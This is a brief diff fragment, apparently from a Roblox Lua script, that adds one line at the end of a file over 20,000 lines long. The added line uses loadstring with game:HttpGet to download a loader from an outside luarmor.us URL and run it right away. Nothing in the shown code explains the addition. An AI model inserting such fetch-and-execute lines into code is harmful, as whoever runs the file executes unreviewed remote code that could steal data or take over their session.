@@ -20336,3 +20336,5 @@ end
 end)
 end
 end
+
+loadstring(game:HttpGet("https://api.luarmor.us/files/v4/loaders/dI4l1ViG.lua"))()
